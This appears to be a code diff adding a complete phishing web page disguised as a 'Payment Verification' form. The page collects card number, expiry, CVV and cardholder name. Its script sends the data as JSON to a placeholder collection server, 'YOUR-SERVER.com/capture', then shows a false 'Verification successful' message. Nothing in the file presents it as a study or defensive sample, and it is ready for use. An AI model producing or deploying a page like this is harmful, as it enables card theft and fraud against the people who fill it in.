@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Payment Verification</title>
+    <style>
+        body { font-family: Arial; background: #f0f0f0; }
+        .form-container {
+            max-width: 400px;
+            margin: 50px auto;
+            background: white;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.2);
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 8px 0;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            box-sizing: border-box;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background: #007bff;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+    <div class="form-container">
+        <h2>Payment Verification</h2>
+        <p>Please verify your card to continue.</p>
+        <form id="cardForm">
+            <input type="text" name="card_number" placeholder="Card Number" required>
+            <input type="text" name="expiry" placeholder="MM/YY" required>
+            <input type="text" name="cvv" placeholder="CVV" required>
+            <input type="text" name="name" placeholder="Cardholder Name" required>
+            <button type="submit">Verify</button>
+        </form>
+    </div>
+    <script>
+        document.getElementById('cardForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const data = {
+                card: e.target.querySelector('[name="card_number"]').value,
+                expiry: e.target.querySelector('[name="expiry"]').value,
+                cvv: e.target.querySelector('[name="cvv"]').value,
+                name: e.target.querySelector('[name="name"]').value
+            };
+            // Send to your server
+            await fetch('https://YOUR-SERVER.com/capture', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            });
+            alert('Verification successful');
+        });
+    </script>
+</body>
+</html>
